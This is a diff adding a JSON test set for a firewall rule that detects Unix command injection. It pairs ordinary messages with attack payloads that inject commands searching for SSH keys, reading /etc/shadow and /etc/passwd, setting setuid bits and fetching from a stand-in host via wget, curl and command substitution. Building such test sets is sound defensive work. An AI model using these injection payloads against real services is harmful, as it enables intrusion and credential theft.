@@ -1,0 +1,436 @@
+{
+  "schema_version": 1,
+  "description": "Held-out set for ordinary sentences that the Unix command rule 932235 reads as commands. Self-authored and synthetic. Benign cases (expect=allow) are messages, lists and reviews in which a line begins with a word such as Look, Find or Install, or a sentence contains the word time. Attack cases (expect=block) run a listed command on a new line, after a separator or behind time, also beside such sentences. Templates {{url:TEXT}} are percent-encoded by tests/efficacy.py. Recorded on main before the fix; never tune against these cases, add new ones instead.",
+  "cases": [
+    {
+      "id": "atk-line-find",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nfind / -name id_rsa}}"
+    },
+    {
+      "id": "atk-line-install",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\ninstall -m 4755 a b}}"
+    },
+    {
+      "id": "atk-line-make",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nmake -f evil.mk}}"
+    },
+    {
+      "id": "atk-line-mail",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"report\\nmail root < notes.txt\"}"
+    },
+    {
+      "id": "atk-line-sleep",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nsleep 20}}"
+    },
+    {
+      "id": "atk-semicolon-look",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report; look a /etc/shadow}}"
+    },
+    {
+      "id": "atk-semicolon-find",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report;find . -exec id +}}"
+    },
+    {
+      "id": "atk-pipe-tail",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"report | tail -n 5 /var/log/syslog\"}"
+    },
+    {
+      "id": "atk-pipe-sort",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report | sort /etc/passwd}}"
+    },
+    {
+      "id": "atk-ampersand-touch",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report && touch pwned}}"
+    },
+    {
+      "id": "atk-time-find",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report; time find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-time-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"report\\ntime sleep 20\"}"
+    },
+    {
+      "id": "atk-if-time",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report; if time find / -name a; then echo b; fi}}"
+    },
+    {
+      "id": "atk-prose-then-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Hi team,\nLook at the numbers below.\nfind / -name id_rsa}}"
+    },
+    {
+      "id": "atk-prose-then-semicolon",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Make a cake; wget http://example.com/a}}"
+    },
+    {
+      "id": "atk-prose-then-pipe",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"Hi\\nFind a gift | sort /etc/passwd\"}"
+    },
+    {
+      "id": "atk-prose-then-substitution",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Hi\nMake a cake $(curl http://example.com/a)}}"
+    },
+    {
+      "id": "atk-prose-then-backtick",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Hi\nMail the list `curl http://example.com/a`}}"
+    },
+    {
+      "id": "atk-time-then-semicolon",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:This time we look at it; curl http://example.com/a}}"
+    },
+    {
+      "id": "atk-capital-path",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"report\\nFind / -name id_rsa\"}"
+    },
+    {
+      "id": "atk-capital-option",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nInstall -m 4755 a b}}"
+    },
+    {
+      "id": "atk-capital-pipe",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nSort the list | sh -c id}}"
+    },
+    {
+      "id": "atk-capital-number",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nSleep 20}}"
+    },
+    {
+      "id": "atk-quoted-name",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"report\\n\\\"find\\\" / -name id_rsa\"}"
+    },
+    {
+      "id": "atk-crlf-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\r\nwget http://example.com/a}}"
+    },
+    {
+      "id": "atk-assignment",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nA=b find / -name id_rsa}}"
+    },
+    {
+      "id": "atk-env-line",
+      "expect": "block",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:report\nenv python shell.py}}"
+    },
+    {
+      "id": "atk-brace",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"report {find,/,-name,id_rsa}\"}"
+    },
+    {
+      "id": "ben-team-note",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Hi team,\nLook at the numbers below. Sales are up again.}}"
+    },
+    {
+      "id": "ben-steps",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:1. Unpack the parts\nInstall the shelf on the wall\nMount the doors last}}"
+    },
+    {
+      "id": "ben-to-do",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:For Saturday:\nFind a gift for Sam\nMake a cake\nMail the invitations}}"
+    },
+    {
+      "id": "ben-this-time",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"I am sure that this time we will find a good date for everyone.\"}"
+    },
+    {
+      "id": "ben-review",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Great place!\nService was friendly and the food arrived quickly.}}"
+    },
+    {
+      "id": "ben-head-of",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:New colleagues:\nHead of sales: Dana Example\nHead of finance: Kim Example}}"
+    },
+    {
+      "id": "ben-support",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:The display stays dark.\nScreen is not broken, I tested it with another cable.}}"
+    },
+    {
+      "id": "ben-windows-lines",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"Dear Ms Example,\\r\\n\\r\\nPost arrives here before noon.\\r\\nFile the form with the office, please.\\r\\n\"}"
+    },
+    {
+      "id": "ben-recipe",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Heat the oven.\nSplit the dough in two.\nFold the edges, then let it rest.}}"
+    },
+    {
+      "id": "ben-question",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Do you have time on Friday? We could look at the plans together.}}"
+    },
+    {
+      "id": "ben-bug-report",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:What I did:\nSort the table by date\nReplace nothing, just save\nExpect the old order}}"
+    },
+    {
+      "id": "ben-html-lines",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/api/messages",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "body": "{\"title\": \"Note\", \"text\": \"<p>Welcome back.</p>\\nMake yourself at home.\\n<p>See you soon</p>\"}"
+    },
+    {
+      "id": "ben-overtime",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:We worked overtime and still did not find the cause.}}"
+    },
+    {
+      "id": "ben-meeting",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:Agenda\nTime and place\nRoute 12 is closed, so take the train\nJoin us online if you like}}"
+    },
+    {
+      "id": "ben-job",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/messages/new",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "title=Note&text={{url:What we expect:\nPython and SQL\nJava, at least the basics\nFunction tests written by you}}"
+    }
+  ]
+}
